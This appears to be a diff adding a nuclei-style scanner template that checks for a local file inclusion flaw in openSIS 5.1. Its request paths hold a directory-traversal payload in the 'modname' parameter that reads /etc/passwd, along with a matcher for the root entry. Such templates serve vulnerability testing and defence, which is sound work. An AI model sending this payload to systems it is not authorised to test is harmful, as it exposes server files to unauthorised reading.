@@ -1,0 +1,32 @@
+id: opensis-lfi
+name: openSIS 5.1 - Local File Inclusion
+author: pikpikcu
+severity: high
+description: openSIS 5.1 is vulnerable to local file inclusion and allows attackers to obtain potentially sensitive information by executing arbitrary local scripts in the context of the web server process. This may allow the attacker to compromise the application and computer; other attacks are also possible.
+tags:
+- opensis
+- lfi
+- edb
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/38039
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /opensis/ajax.php?modname=misc/../../../../../../../../../../../../../etc/passwd&bypass=Transcripts.php
+  - /ajax.php?modname=misc/../../../../../../../../../../../../../etc/passwd&bypass=Transcripts.php
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:[x*]:0:0)
+  - type: status
+    status:
+    - 200
